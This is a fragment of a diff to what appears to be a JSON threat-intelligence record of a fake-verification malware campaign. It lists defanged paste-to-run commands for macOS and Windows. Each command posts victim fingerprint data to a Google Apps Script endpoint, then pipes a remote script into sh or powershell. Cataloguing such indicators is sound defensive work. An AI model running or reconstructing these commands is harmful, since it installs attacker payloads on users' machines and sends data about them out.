-    "curl -sL -d \"id=dcd17792-cbe0-44fb-b7b4-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww.zavorky.cz%2F&os=Mac%2015&lastVisitAt=2026-11-23T03%3A09%3A49.725Z&lastShellAt=2026-11-23T03%3A09%3A49.725Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh"
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=fed66805-ee36-4f25-9e99-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwww.zavorky.cz%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-05T12%3A46%3A18.812Z\"\" -d \"\"lastShellAt=2026-12-05T12%3A46%3A18.812Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\"",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=9eb7d189-b40f-48a7-ad6b-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fwww.zavorky.cz%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-03T07%3A07%3A18.242Z\"\" -d \"\"lastShellAt=2026-12-03T07%3A07%3A18.242Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
    ],
    "connects_to": [
     "fingerprint-veri.info",
